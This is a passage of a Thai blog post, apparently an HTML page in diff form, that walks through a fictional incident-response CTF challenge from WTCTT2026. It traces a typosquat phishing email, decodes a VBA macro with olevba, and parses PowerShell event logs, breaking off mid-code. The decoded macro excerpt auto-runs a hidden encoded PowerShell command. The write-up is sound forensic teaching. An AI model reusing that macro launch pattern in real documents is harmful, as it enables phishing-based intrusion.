@@ -1,0 +1,854 @@
+<!DOCTYPE html>
+
+<html lang="th">
+<head>
+<script>
+(function(){var s=localStorage.getItem('siteLang');var a=(navigator.language||'').toLowerCase().startsWith('th')?'th':'en';document.documentElement.classList.add('lang-'+(s||a));})();
+</script>
+<meta charset="utf-8"/>
+<meta content="width=device-width, initial-scale=1.0" name="viewport"/>
+<title>Wowza Lockdown: เฉลยโจทย์ WTCTT2026 หมวด Digital Forensic / IR (Hard) | Sabastiaz</title>
+<meta content="ไล่รอยผู้บุกรุกจากอีเมล phishing ผ่าน macro, PowerShell log, registry และ egress.db เพื่อเก็บ 4 marker แล้ว reverse locker.bin ถอด Victim-ID เป็น flag" name="description"/>
+<meta content="Ratthapong Sommanus (Sabastiaz)" name="author"/>
+<meta content="index, follow" name="robots"/>
+<meta content="#1a1008" name="theme-color"/>
+<meta content="Wowza Lockdown: เฉลยโจทย์ WTCTT2026 หมวด Digital Forensic / IR (Hard) | Sabastiaz" property="og:title"/>
+<meta content="ไล่รอยผู้บุกรุกจากอีเมล phishing ผ่าน macro, PowerShell log, registry และ egress.db เพื่อเก็บ 4 marker แล้ว reverse locker.bin ถอด Victim-ID เป็น flag" property="og:description"/>
+<meta content="https://sabastiaz.lol/pic/thumb/wtctt-wowza-lockdown.jpg" property="og:image"/>
+<meta content="summary_large_image" name="twitter:card"/>
+<link href="../style.css" rel="stylesheet"/>
+<link href="../nav.css?v=1797574476" rel="stylesheet"/>
+<link href="../favicon.ico?v=6" rel="icon" type="image/x-icon"/>
+<link href="../favicon-32.png?v=6" rel="icon" sizes="32x32" type="image/png"/>
+<link href="../favicon-16.png?v=6" rel="icon" sizes="16x16" type="image/png"/>
+<link href="https://sabastiaz.lol/blog/wowza-lockdown-wtctt-2026.html" rel="canonical"/>
+
+<style>
+    .post-cover{margin:0 0 1.6rem;border-radius:8px;overflow:hidden;border:1px solid rgba(201,168,76,.18);aspect-ratio:16/9;background:rgba(0,0,0,.3)}
+    .post-cover img{display:block;width:100%;height:100%;object-fit:cover}
+    .post-cover{margin:0 0 1.6rem;border-radius:8px;overflow:hidden;border:1px solid rgba(201,168,76,.18);background:rgba(0,0,0,.3)}
+    .post-cover img{display:block;width:100%;height:auto}
+    .post-back{display:inline-flex;align-items:center;gap:.4rem;font-family:'Cinzel',serif;font-size:.7rem;letter-spacing:.12em;color:var(--text-muted);text-decoration:none;margin-bottom:2rem;transition:color .2s}
+    .post-back:hover{color:var(--gold)}
+    .post-header{margin-bottom:3rem;padding-bottom:2rem;border-bottom:1px solid rgba(201,168,76,.15)}
+    .post-tags{display:flex;gap:.5rem;flex-wrap:wrap;margin-bottom:1rem}
+    .post-tag{font-family:'Cinzel',serif;font-size:.6rem;letter-spacing:.08em;padding:.15rem .5rem;border-radius:2px}
+    .tag-en    {color:#6bc5d2;background:rgba(107,197,210,.1);border:1px solid rgba(107,197,210,.22)}
+    .tag-th    {color:#c39bd3;background:rgba(195,155,211,.1);border:1px solid rgba(195,155,211,.22)}
+    .tag-cert  {color:var(--gold2);background:rgba(201,168,76,.1);border:1px solid rgba(201,168,76,.22)}
+    .tag-lab   {color:#5dba6a;background:rgba(93,186,106,.1);border:1px solid rgba(93,186,106,.22)}
+    .tag-pentest{color:#e07b5a;background:rgba(224,123,90,.1);border:1px solid rgba(224,123,90,.22)}
+    .tag-life  {color:#a89bc2;background:rgba(168,155,194,.1);border:1px solid rgba(168,155,194,.22)}
+    .tag-ctf   {color:#63d4af;background:rgba(99,212,175,.1);border:1px solid rgba(99,212,175,.22)}
+    .post-meta-row{display:flex;align-items:center;gap:1.2rem;margin-bottom:1.2rem;font-size:.78rem;color:var(--text-muted)}
+    .post-meta-row .dot{opacity:.3}
+    .post-title{font-family:'Cinzel',serif;font-size:clamp(1.3rem,4vw,2rem);font-weight:700;color:var(--text);line-height:1.35;margin:0}
+    .post-body{max-width:740px;line-height:1.9;color:var(--text-muted);font-size:.97rem}
+    .post-body h2{font-family:'Cinzel',serif;font-size:1.05rem;font-weight:600;color:var(--gold);margin:2.5rem 0 1rem;padding-bottom:.4rem;border-bottom:1px solid rgba(201,168,76,.15)}
+    .post-body h3{font-family:'Cinzel',serif;font-size:.88rem;font-weight:600;color:var(--text);margin:1.8rem 0 .8rem}
+    .post-body h4{font-family:'Cinzel',serif;font-size:.8rem;font-weight:600;color:var(--text-muted);margin:1.4rem 0 .6rem}
+    .post-body p{margin:0 0 1.2rem}
+    .post-body ul,.post-body ol{padding-left:1.5rem;margin:0 0 1.2rem}
+    .post-body li{margin-bottom:.4rem}
+    .post-body strong{color:var(--text)}
+    .post-body em{font-style:italic}
+    .post-body code{font-family:'Courier New',monospace;font-size:.84rem;background:rgba(201,168,76,.07);border:1px solid rgba(201,168,76,.15);padding:.1rem .35rem;border-radius:3px;color:var(--gold2)}
+    .post-body pre{background:rgba(0,0,0,.45);border:1px solid rgba(201,168,76,.15);border-radius:4px;padding:1.2rem 1.4rem;overflow-x:auto;margin:0 0 1.5rem}
+    .post-body pre code{background:none;border:none;padding:0;font-size:.82rem;line-height:1.45;color:#c9c9c9}
+    .post-body table{width:100%;border-collapse:collapse;margin:0 0 1.5rem;font-size:.86rem}
+    .post-body th{font-family:'Cinzel',serif;font-size:.65rem;letter-spacing:.06em;color:var(--gold);text-align:left;padding:.6rem .8rem;border-bottom:1px solid rgba(201,168,76,.25)}
+    .post-body td{padding:.5rem .8rem;border-bottom:1px solid rgba(201,168,76,.08)}
+    .post-body tr:nth-child(even) td{background:rgba(201,168,76,.02)}
+    .post-body blockquote{border-left:3px solid var(--gold);padding:.8rem 1.4rem;margin:0 0 1.5rem;background:rgba(201,168,76,.04);border-radius:0 4px 4px 0;font-style:italic}
+    .post-body a{color:var(--gold);text-decoration:none}
+    .post-body a:hover{text-decoration:underline}
+    .post-body figure{margin:1.5rem 0 2rem;text-align:center}
+    .post-body figure img{max-width:100%;border-radius:6px;border:1px solid rgba(201,168,76,.12)}
+    .post-body figcaption{font-size:.75rem;color:var(--text-muted);margin-top:.5rem;font-style:italic}
+    .post-body hr{border:none;border-top:1px solid rgba(201,168,76,.15);margin:2rem 0}
+    .source-box{background:rgba(201,168,76,.05);border:1px solid rgba(201,168,76,.2);border-radius:4px;padding:.9rem 1.2rem;margin:0 0 2rem;font-size:.82rem}
+    .source-box p{margin:0 0 .25rem}
+    .source-box p:last-child{margin:0}
+    .post-footer{margin-top:4rem;padding-top:2.5rem;border-top:1px solid rgba(201,168,76,.15);display:flex;align-items:center;justify-content:space-between;flex-wrap:wrap;gap:1.5rem}
+    .author-card{display:flex;align-items:center;gap:1rem}
+    .author-avatar{width:48px;height:48px;border-radius:50%;object-fit:cover;border:2px solid rgba(201,168,76,.3)}
+    .author-name{font-family:'Cinzel',serif;font-size:.85rem;font-weight:600;color:var(--text)}
+    .author-creds{font-size:.7rem;color:var(--text-muted);margin-top:.2rem}
+  .share-section{margin-top:3rem;padding:1.5rem 0;border-top:1px solid rgba(201,168,76,.1)}
+.share-label{font-family:'Cinzel',serif;font-size:.75rem;color:var(--text-muted);letter-spacing:.12em;text-transform:uppercase;display:block;margin-bottom:.9rem}
+.share-buttons{display:flex;gap:.6rem;flex-wrap:wrap}
+.share-btn{display:inline-flex;align-items:center;gap:.45rem;padding:.45rem .9rem;border-radius:4px;font-size:.75rem;font-family:'Cinzel',serif;text-decoration:none;cursor:pointer;border:1px solid rgba(201,168,76,.25);background:rgba(201,168,76,.04);color:var(--text-muted);transition:border-color .2s,color .2s,background .2s}
+.share-btn:hover{border-color:var(--gold);color:var(--gold);background:rgba(201,168,76,.08)}
+.share-btn svg{flex-shrink:0}
+.lb[lang="en"]{display:none}
+html.lang-en .lb[lang="th"]{display:none}
+html.lang-en .lb[lang="en"]{display:block}
+.lang-pill{display:inline-flex;border:1px solid rgba(201,168,76,.3);border-radius:20px;overflow:hidden;font-family:'Cinzel',serif;font-size:.65rem;letter-spacing:.08em}
+.lang-pill a{padding:.28rem .6rem;text-decoration:none;color:var(--text-muted);transition:color .15s,background .15s;line-height:1}
+.lang-pill a.active{background:rgba(201,168,76,.18);color:var(--gold);pointer-events:none}
+.lang-pill a:not(.active):hover{background:rgba(201,168,76,.08);color:var(--text)}
+
+  .post-navlinks{display:flex;justify-content:space-between;gap:1rem;margin-top:1.5rem;flex-wrap:wrap}
+  .post-navlink{flex:1;min-width:200px;background:var(--surface2);border:1px solid rgba(201,168,76,.13);border-radius:4px;padding:1rem 1.2rem;text-decoration:none;transition:all .25s;display:flex;flex-direction:column;gap:.3rem}
+  .post-navlink:hover{border-color:rgba(201,168,76,.4);transform:translateY(-2px)}
+  .post-navlink.next{text-align:right;align-items:flex-end}
+  .post-navlink-label{font-family:'Cinzel',serif;font-size:.6rem;letter-spacing:.12em;text-transform:uppercase;color:var(--text-muted)}
+  .post-navlink-title{font-size:.85rem;color:var(--gold2);line-height:1.4}
+
+  .toc-toggle{position:fixed;top:6rem;left:1.25rem;z-index:850;width:2.4rem;height:2.4rem;border-radius:50%;background:rgba(12,10,8,.85);border:1px solid rgba(201,168,76,.3);color:var(--gold);font-size:1rem;cursor:pointer;display:flex;align-items:center;justify-content:center;backdrop-filter:blur(4px);transition:border-color .2s}
+  .toc-toggle:hover{border-color:var(--gold)}
+  .toc-panel{position:fixed;top:9.5rem;left:1.25rem;z-index:849;width:240px;max-height:60vh;overflow-y:auto;background:rgba(12,10,8,.95);border:1px solid rgba(201,168,76,.25);border-radius:6px;padding:1rem;display:none;backdrop-filter:blur(6px)}
+  .toc-panel.open{display:block}
+  .toc-panel-label{font-family:'Cinzel',serif;font-size:.6rem;letter-spacing:.14em;text-transform:uppercase;color:var(--gold);opacity:.7;margin-bottom:.6rem}
+  .toc-list{list-style:none;margin:0;padding:0;display:flex;flex-direction:column;gap:.4rem}
+  .toc-list a{font-size:.78rem;color:var(--text-muted);text-decoration:none;line-height:1.4;display:block}
+  .toc-list a:hover{color:var(--gold)}
+  @media (max-width:1100px){.toc-toggle,.toc-panel{display:none}}
+  /* Page backdrop: this post's cover art, dimmed so the text stays readable */
+  body::before{content:'';position:fixed;inset:0;z-index:-1;pointer-events:none;
+    background:radial-gradient(ellipse 90% 70% at 50% 0%,rgba(10,9,14,.55),rgba(10,9,14,.92) 70%),
+               linear-gradient(180deg,rgba(10,9,14,.35) 0%,rgba(10,9,14,.9) 55%,#0a090e 100%),
+               url('../pic/thumb/hogweird.jpg') center top/cover no-repeat;
+    filter:saturate(.9)}
+  /* Readability over the backdrop: larger, brighter text on a soft reading panel */
+  .page .content{max-width:880px;margin:0 auto;padding:2.4rem clamp(1.2rem,4vw,3.2rem) 3rem;
+    background:linear-gradient(180deg,rgba(12,10,16,.78),rgba(12,10,16,.9));border:1px solid rgba(201,168,76,.14);border-radius:14px;
+    box-shadow:0 30px 80px rgba(0,0,0,.55);backdrop-filter:blur(6px);-webkit-backdrop-filter:blur(6px)}
+  .post-body{position:relative;max-width:none;font-size:1.12rem;line-height:1.85;color:#ddd3bd}
+  .post-body strong,.post-body b{color:#f3e7c8}
+  .post-body h2{font-size:1.3rem}
+  .post-body h3{font-size:1.08rem}
+  .post-body code{font-size:.95rem}
+  .post-body pre code{font-size:.92rem}
+  .post-body img{display:block;max-width:100%;height:auto;margin:1.4rem auto;border-radius:8px}
+  .post-title{font-size:clamp(1.5rem,3.6vw,2.4rem)}
+  .post-meta-row{font-size:.88rem}
+  @media (max-width:640px){.page .content{border-radius:0;border-left:0;border-right:0}.post-body{font-size:1.04rem}}
+  .post-body table{display:block;max-width:100%;overflow-x:auto}
+  .post-body a,.post-body code{overflow-wrap:anywhere}
+</style>
+</head>
+<body>
+<canvas id="stars-canvas"></canvas>
+<nav>
+<a class="nav-logo" href="../index.html">Sabastiaz 🪄</a>
+<ul class="nav-links"><li><a href="../index.html">Home</a></li><li><a href="../about.html">About</a></li><li class="nav-group"><span class="nav-group-btn" tabindex="0">Mastery ▾</span><ul class="nav-drop"><li><a href="../skills.html"><b>Spells</b><small>Certifications</small></a></li><li><a href="../tools.html"><b>Arsenal</b><small>Tools &amp; projects</small></a></li><li><a href="../honor.html"><b>Honours</b><small>Awards &amp; recognition</small></a></li></ul></li><li class="nav-group is-active"><span class="nav-group-btn" tabindex="0">Archives ▾</span><ul class="nav-drop"><li><a href="../writings.html"><b>Tomes</b><small>Blog &amp; research</small></a></li><li><a class="active" href="../trials.html"><b>Trials</b><small>Labs &amp; challenges</small></a></li></ul></li><li><a href="../wowza.html">Wowza</a></li><li><a href="../event.html">Events</a></li><li><a href="../changelog.html">Updates</a></li><li><a href="../contact.html">Owl Post</a></li><li><a href="../book-of-light.html">📖</a></li><li><a href="../cocacola.html">🥤</a></li></ul>
+
+<div class="lang-pill" id="lang-pill">
+<a class="lang-th" href="#">TH</a>
+<a class="lang-en" href="#">EN</a>
+</div>
+<button aria-expanded="false" aria-label="Menu" class="nav-hamburger" id="nav-hamburger"><span></span><span></span><span></span></button>
+</nav>
+
+<button class="toc-toggle" id="toc-toggle" aria-label="Table of contents">📜</button>
+<div class="toc-panel" id="toc-panel">
+  <div class="toc-panel-label">✦ Table of Contents ✦</div>
+  <ul class="toc-list" id="toc-list"></ul>
+</div>
+
+<div class="page">
+<div class="content">
+<a class="post-back" href="../trials.html">← Back to Trials</a>
+<div class="post-header">
+<div class="post-cover"><img alt="Wowza Lockdown" src="../pic/thumb/wtctt-wowza-lockdown.jpg"/></div>
+<div class="post-tags">
+<span class="post-tag tag-th">TH</span>
+<span class="post-tag tag-ctf">CTF</span>
+<span class="post-tag tag-lab">Digital Forensic / IR</span>
+</div>
+<div class="post-meta-row">
+<span>December 25, 2026</span><span class="dot">✦</span><span>16 min read</span>
+</div>
+<h1 class="post-title">Wowza Lockdown: เฉลยโจทย์ WTCTT2026 หมวด Digital Forensic / IR (Hard)</h1>
+</div>
+
+<div class="post-body">
+<p>เช้าวันจันทร์ที่ 10 พฤศจิกายน โรงงานของ Wowza Industries ทั้ง 4 แห่งหยุดผลิต ERP ล่ม และมี <code>ransom_note.txt</code> ขึ้นทุกเครื่อง ฝ่าย IT บอกว่าระบบโดนล็อกตอนตี 6 แต่ SOC เชื่อว่าผู้บุกรุกอยู่ในระบบมานานกว่านั้นมาก และขโมยข้อมูลไปก่อนแล้ว (double extortion)</p>
+<p>โจทย์ให้ artifact จากหลายแหล่ง ได้แก่ mail gateway, PowerShell log, registry ของ 4 เครื่อง, firewall และไฟล์ locker ที่ผู้บุกรุกทิ้งไว้ ไม่มีใครรู้ว่าเข้ามาทางไหน เครื่องไหน เมื่อไหร่ ใน note มีแค่ <strong>Victim-ID</strong> ที่ "ผูกกับการมาเยือน" ของแก๊ง ถ้าเดินตามรอยครบทุกจุดจะถอดมันออกมาเป็น flag ได้</p>
+<p>โพสต์นี้เดินทีละขั้นว่าเจอเบาะแสอะไร ทำไมถึงทำขั้นนั้น คำสั่งที่รันจริง ผลลัพธ์ที่ได้ และตัวหลอกที่คนมักหลงทาง</p>
+<blockquote><p><strong>ข้อมูลโจทย์</strong></p>
+<table><thead><tr><th></th><th></th></tr></thead><tbody><tr><td>งาน</td><td>Women Thailand Cyber Top Talent 2026 (WTCTT2026)</td></tr><tr><td>โจทย์</td><td>ข้อ 9 - Wowza Lockdown</td></tr><tr><td>หมวด</td><td>Digital Forensic / Incident Response</td></tr><tr><td>ระดับ</td><td>Hard</td></tr><tr><td>คะแนน</td><td>300</td></tr><tr><td>ผู้ออกโจทย์</td><td>Sabastiaz</td></tr><tr><td>ไฟล์ที่ให้</td><td><code>email_headers.mbox</code>, <code>PowerShell-Operational.evtx</code>, <code>FIN-PC-07_NTUSER.DAT</code>, <code>ERP-APP-01_SOFTWARE</code>, <code>PLANT-HMI-02_SOFTWARE</code>, <code>BKP-SRV-01_SOFTWARE</code>, <code>egress.db</code>, <code>locker.bin</code>, <code>ransom_note.txt</code></td></tr><tr><td>รูปแบบ flag</td><td><code>WTCTT2026{...}</code> (ส่งเฉพาะข้อความในวงเล็บปีกกา)</td></tr></tbody></table>
+<p>บริษัท โดเมน และข้อมูลทั้งหมดเป็นเรื่องสมมติ ไม่มี malware จริง (<code>locker.bin</code> แค่ XOR buffer ในตัวเองแล้วพิมพ์ออกหน้าจอ)</p></blockquote>
+<p>Hint จากโจทย์: <em>"ผู้บุกรุกต้องตั้งชื่อให้ของที่ตัวเองสร้างเสมอ ชื่อเหล่านั้นอยู่ในที่ที่ต่างกันทุกขั้นตอน และบางที่มีของคล้ายกันปนอยู่หลายอัน"</em> ประโยคนี้บอกโครงทั้งข้อ คือเก็บ "ชื่อ" ที่ผู้บุกรุกตั้ง 4 อย่าง จาก 4 artifact และในแต่ละที่มีตัวหลอกที่หน้าตาคล้ายกัน</p>
+<h2>ภาพรวมการแก้ (Flow)</h2>
+<figure><img alt="Flow การแก้โจทย์" loading="lazy" src="../pic/blog/wtctt2026/wowza-lockdown/00_flow.webp"/><figcaption>Flow การแก้โจทย์</figcaption></figure>
+<p>สรุป flow:</p>
+<ol><li>หาเมล phishing จากโดเมนผู้ส่งที่สะกดต่างจากโดเมนบริษัทแค่ตัวเดียว แล้วแตกไฟล์แนบ <code>.doc</code> ออกมา</li><li>รัน <code>olevba</code> ถอดสตริงที่ซ่อนใน macro ได้ campaign id (<code>0rch1d</code>) และ User-Agent ที่มี <code>cid=</code> ซึ่งจะใช้เป็นตัวเชื่อมไป log</li><li>ประกอบ PowerShell 4104 ที่ถูกแบ่งเป็นหลาย record ตาม <code>ScriptBlockId</code> หา stager ที่มี <code>cid=0rch1d</code> ได้ mutex, host, drop path และเวลา staging</li><li>เปิด registry hive หา Run value ที่ชี้ไป drop path ตรงตัว ได้ชื่อ persistence และ IP ของเครื่อง</li><li>parse TLS ClientHello ใน <code>egress.db</code> หา SNI ที่เครื่องนั้นเพิ่งติดต่อครั้งแรกหลังเวลา staging</li><li>reverse <code>locker.bin</code> ได้ key schedule แล้วนำ 4 marker มาถอด Victim-ID</li></ol>
+<table><thead><tr><th>Artifact</th><th>ได้อะไร</th><th>ใช้ในขั้นต่อไป</th></tr></thead><tbody><tr><td><code>email_headers.mbox</code> + ไฟล์แนบ</td><td>โดเมนปลอม, campaign id <code>0rch1d</code></td><td>ค้น 4104 ที่มี <code>cid=0rch1d</code></td></tr><tr><td><code>PowerShell-Operational.evtx</code></td><td>mutex <code>sunr1se</code>, host <code>FIN-PC-07</code>, drop path, เวลา staging</td><td>จับคู่ Run value, ตั้งเวลาตัดใน egress</td></tr><tr><td>4 registry hive</td><td>Run value <code>t4ng0Helper</code>, IP <code>10.20.4.37</code></td><td>เลือก host ใน <code>egress.db</code></td></tr><tr><td><code>egress.db</code></td><td>SNI ใหม่หลัง staging, label <code>v3lvet</code></td><td>ประกอบ key</td></tr><tr><td><code>locker.bin</code></td><td>ลำดับ 2,0,3,1 และสูตร rotate/xor</td><td>ถอด Victim-ID</td></tr></tbody></table>
+<p>ไทม์ไลน์ของเหตุการณ์ที่ได้หลังไล่ครบ:</p>
+<figure><img alt="Intrusion timeline" loading="lazy" src="../pic/blog/wtctt2026/wowza-lockdown/06_timeline.webp"/><figcaption>Intrusion timeline</figcaption></figure>
+<hr/>
+<h2>ขั้นที่ 1: ARRIVAL - หาเมล phishing และแตกไฟล์แนบ</h2>
+<h3>เป้าหมายของขั้นนี้</h3>
+<p>หาว่าผู้บุกรุกเข้ามาทางไหน และดึง marker แรก (campaign id) จาก macro ในไฟล์แนบ</p>
+<h3>ทำไมต้องทำ / มองหาอะไร</h3>
+<p>โจทย์บอกว่า "ไม่มีใครรู้ว่าเข้ามาทางไหน" แต่ artifact ชุดเดียวที่ปรากฏก่อนเวลาอื่นทั้งหมดคืออีเมล สิ่งที่มองหาคือเมลที่ (ก) ผู้ส่งแอบอ้างเป็นคนในบริษัท (ข) ไม่ผ่านการตรวจ SPF/DKIM/DMARC (ค) มีไฟล์แนบที่ชวนให้เปิด ถ้าเทียบโดเมนผู้ส่งกับ <code>wowza.co.th</code> แล้วต่างกันแค่ 1 ตัวอักษร (Levenshtein distance = 1) คือ typosquat</p>
+<h3>วิธีทำ</h3>
+<p>ใช้ Python <code>mailbox</code> ไล่ทุกเมล พิมพ์โดเมนผู้ส่ง ผลตรวจ <code>Authentication-Results</code> และระยะห่างจากโดเมนบริษัท:</p>
+<pre><code>import mailbox, re
+for i, m in enumerate(mailbox.mbox("dist/email_headers.mbox")):
+    dom = re.search(r"@([\w.\-]+)&gt;?", m["From"]).group(1)
+    print(i, f"{dom:24}", m["Authentication-Results"].split(";", 1)[1].strip(),
+          "| attach:", [p.get_filename() for p in m.walk() if p.get_filename()])</code></pre>
+<h3>ผลลัพธ์</h3>
+<pre><code>0 wowza.co.th              spf=pass; dkim=pass; dmarc=pass | attach: []
+1 wowza.co.th              spf=pass; dkim=pass; dmarc=pass | attach: []
+2 thaipalm-supply.co.th    spf=pass; dkim=pass; dmarc=pass | attach: ['TPS-88213.pdf']
+3 promo-mail.example       spf=fail; dkim=none; dmarc=fail | attach: []
+4 wowza.co.th              spf=pass; dkim=pass; dmarc=pass | attach: []
+5 wowza.co.th              spf=pass; dkim=pass; dmarc=pass | attach: []
+6 wowsa.co.th              spf=fail smtp.mailfrom=wowsa.co.th; dkim=none; dmarc=fail | attach: ['Q4_Budget_Revision.doc']</code></pre>
+<p>เมลที่ 6 คือเป้าหมาย ดู header เต็มและแตกไฟล์แนบ:</p>
+<pre><code>for p in m.walk():
+    if p.get_filename():
+        open(p.get_filename(), "wb").write(p.get_payload(decode=True))</code></pre>
+<pre><code>From: Siriporn K. (CFO) &lt;siriporn.k@wowsa.co.th&gt;
+To: cfo.assistant@wowza.co.th
+Date: Tue, 27 Oct 2026 09:14:03 +0700
+Received: from mail-gw.wowsa-cdn.example ([203.0.113.77]) by mx1.wowza.co.th; Tue, 27 Oct 2026 09:14:03 +0700
+Authentication-Results: mx1.wowza.co.th; spf=fail smtp.mailfrom=wowsa.co.th; dkim=none; dmarc=fail
+Body: รบกวนเปิดไฟล์แนบแล้วกด Enable Content เพื่อดูสูตรที่ปรับใหม่ก่อนเข้าประชุมนะคะ
+
+$ file Q4_Budget_Revision.doc
+Q4_Budget_Revision.doc: CDFV2 Microsoft Word</code></pre>
+<figure><img alt="Phishing headers" loading="lazy" src="../pic/blog/wtctt2026/wowza-lockdown/01_phish_headers.webp"/><figcaption>Phishing headers</figcaption></figure>
+<p>ไฟล์แนบเป็น OLE2 จริง (<code>CDFV2</code>) ไม่ใช่ข้อความเฉย ๆ ต้องใช้ <code>olevba</code> อ่าน VBA ข้างใน:</p>
+<pre><code>olevba Q4_Budget_Revision.doc</code></pre>
+<pre><code>Private Function Dec(a As Variant) As String
+    Dim v As Variant, s As String
+    For Each v In a
+        s = s &amp; Chr(v - 3)
+    Next v
+    Dec = s
+End Function
+...
+Private Sub Document_Open()
+    Dim campaignId As String, dropDir As String, ua As String, docRev As String
+    docRev = Dec(Array(117,54,121,52,118,52,51,113,58))
+    campaignId = Dec(Array(51,117,102,107,52,103))
+    dropDir = Environ("ProgramData") &amp; "\" &amp; Dec(Array(90,114,122,125,100,88,115,103,100,119,104))
+    ua = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) cid=" &amp; campaignId
+    MkDir dropDir
+    Shell "powershell.exe -NoP -W Hidden -Enc " &amp; ReadStager(dropDir), vbHide
+End Sub
+...
+    ReadStager = Pad(0) &amp; Dec(Array(118,119,100,106,104,52,49,101,57,55))</code></pre>
+<p>olevba ยังสรุปให้ด้วยว่ามี <code>Document_Open</code> (AutoExec), <code>Shell</code>, <code>powershell</code>, <code>MkDir</code> เป็น keyword น่าสงสัย ฟังก์ชัน <code>Dec</code> ลบ 3 ออกจากทุกตัวเลขแล้วแปลงเป็นตัวอักษร (Caesar shift 3) ถอดทุก array:</p>
+<pre><code>dec = lambda a: "".join(chr(x - 3) for x in a)</code></pre>
+<pre><code>docRev      r3v1s10n7
+campaignId  0rch1d
+dropDir     WowzaUpdate
+ReadStager  stage1.b64</code></pre>
+<figure><img alt="Macro decode" loading="lazy" src="../pic/blog/wtctt2026/wowza-lockdown/02_macro_decode.webp"/><figcaption>Macro decode</figcaption></figure>
+<h3>อ่านผลอย่างไร และเอาอะไรไปใช้ขั้นต่อไป</h3>
+<ul><li><strong><code>campaignId = 0rch1d</code> คือ marker 1 (ARRIVAL)</strong></li><li>macro ใส่ <code>cid=0rch1d</code> ลงใน User-Agent ของคำสั่งดาวน์โหลด ถ้าจะเจอ stager ในขั้นที่ 2 ให้มองหา script ที่มีสตริง <code>cid=0rch1d</code> นี้ นี่คือกุญแจเชื่อม mail log กับ endpoint log</li><li><code>Shell "powershell.exe -NoP -W Hidden -Enc ..."</code> บอกว่าขั้นต่อไปต้องดู PowerShell log</li></ul>
+<h3>ทางตัน / ตัวหลอกที่มักเจอ</h3>
+<ul><li>เมล <code>promo-mail.example</code> ก็ SPF fail เหมือนกัน แต่ไม่ได้เลียนโดเมนบริษัทและไม่มีไฟล์แนบ เป็นสแปมธรรมดา</li><li>เมล <code>thaipalm-supply.co.th</code> มีไฟล์แนบ PDF แต่ SPF/DKIM/DMARC ผ่านหมด และโดเมนไม่เหมือน wowza</li><li>ในเมลมองเผิน ๆ เหมือนส่งจาก <code>wowza.co.th</code> (ชื่อผู้ส่ง "Siriporn K." ซ้ำกับเมลปกติ) ต้องดูโดเมนทีละตัว <code>wowsa</code> กับ <code>wowza</code> ต่างกันแค่ s/z</li><li>array อื่นใน macro เป็นตัวหลอก: <code>docRev</code> (<code>r3v1s10n7</code>) ดูเหมือน marker แต่ไม่เคยถูกใช้ต่อ, <code>dropDir</code> (<code>WowzaUpdate</code>) ใช้ในขั้นที่ 3 ไม่ใช่ marker, <code>stage1.b64</code> ไม่มีไฟล์นี้ใน artifact ตัวไหน ตัวที่ถูกนำไปใส่ใน User-Agent (<code>cid=</code>) คือ <code>campaignId</code> ตัวเดียว</li><li>ถ้าเปิดไฟล์ด้วย <code>strings</code> จะไม่เห็นสตริงพวกนี้ เพราะ VBA ถูกบีบอัดใน OLE stream ต้องใช้ <code>olevba</code>/<code>oledump</code> เท่านั้น</li></ul>
+<hr/>
+<h2>ขั้นที่ 2: EXECUTION - ประกอบ PowerShell 4104 ที่ถูกแบ่งเป็นชิ้น</h2>
+<h3>เป้าหมายของขั้นนี้</h3>
+<p>หา stager จริงใน <code>PowerShell-Operational.evtx</code> เพื่อเอา marker 2 (mutex) พร้อมระบุเครื่องที่โดน, drop path และเวลาที่ผู้บุกรุกรวบรวมข้อมูลก่อน exfil</p>
+<h3>ทำไมต้องทำ / มองหาอะไร</h3>
+<p>Event ID 4104 คือ Script Block Logging ซึ่งบันทึกสคริปต์หลังถอด obfuscate แล้ว ขั้นที่ 1 บอกว่าต้องหา script ที่มี <code>cid=0rch1d</code> ถ้า grep ทีละ record จะไม่ตรงทุกกรณี เพราะ block ยาวถูกแบ่งเป็นหลาย record (<code>MessageNumber</code>/<code>MessageTotal</code>) ที่ใช้ <code>ScriptBlockId</code> เดียวกัน ต้องประกอบก่อนอ่าน</p>
+<h3>วิธีทำ</h3>
+<p>อ่าน evtx ด้วย <code>python-evtx</code> แล้วดูก่อนว่ามีกี่ record และ grep ธรรมดาเจออะไร:</p>
+<pre><code>import xml.etree.ElementTree as ET
+from collections import Counter, defaultdict
+from Evtx.Evtx import Evtx
+NS = {"e": "http://schemas.microsoft.com/win/2004/08/events/event"}
+rows = []
+with Evtx("dist/PowerShell-Operational.evtx") as log:
+    for r in log.records():
+        x = ET.fromstring(r.xml())
+        comp = x.find("e:System/e:Computer", NS).text
+        ts = x.find("e:System/e:TimeCreated", NS).get("SystemTime")
+        d = {i.get("Name"): i.text or "" for i in x.findall("e:EventData/e:Data", NS)}
+        rows.append((ts, comp, d))
+print(Counter(c for _, c, _ in rows))
+print("fields:", list(rows[0][2]))
+print("records containing 'sunr1se':", sum("sunr1se" in d["ScriptBlockText"] for _, _, d in rows))
+for ts, c, d in rows:
+    if d["MessageTotal"] != "1":
+        print(ts, c, d["ScriptBlockId"][:8], d["MessageNumber"], "/", d["MessageTotal"],
+              repr(d["ScriptBlockText"][-34:]))</code></pre>
+<h3>ผลลัพธ์</h3>
+<pre><code>Counter({'FIN-PC-07.wowza.co.th': 47, 'BKP-SRV-01.wowza.co.th': 43, 'ERP-APP-01.wowza.co.th': 38, 'PLANT-HMI-02.wowza.co.th': 37})
+fields: ['MessageNumber', 'MessageTotal', 'ScriptBlockText', 'ScriptBlockId', 'Path']
+records containing 'sunr1se': 0
+2026-10-27T02:22:41.350000Z FIN-PC-07.wowza.co.th 2b310cdc 1 / 3 "d=0rch1d'\n$mutexName = 'Global\\sun"
+2026-10-27T02:22:41.700000Z FIN-PC-07.wowza.co.th 2b310cdc 2 / 3 " Join-Path $env:ProgramData 'Wowza"
+2026-10-27T02:22:42.050000Z FIN-PC-07.wowza.co.th 2b310cdc 3 / 3 't -UserAgent $ua -UseBasicParsing\n'</code></pre>
+<p>มี 165 record, 163 block จริง grep <code>sunr1se</code> ได้ 0 record เพราะ mutex ถูกตัดกลางคำ (fragment แรกมี <code>cid=0rch1d</code> ครบ จึงจับได้ด้วย <code>cid</code> แต่ชื่อ mutex อยู่ครึ่งเดียว) (<code>sun</code> | <code>r1se</code>) ที่ขอบ fragment 1/2 และ <code>Wowza</code> | <code>Update</code> ที่ขอบ fragment 2/3 ต้องรวมตาม <code>ScriptBlockId</code> เรียงด้วย <code>MessageNumber</code>:</p>
+<pre><code>blocks = defaultdict(dict)
+for ts, comp, d in rows:
+    blocks[d["ScriptBlockId"]][int(d["MessageNumber"])] = d["ScriptBlockText"]
+for sid, parts in blocks.items():
+    text = "".join(parts[i] for i in sorted(parts))
+    if "cid=0rch1d" in text:
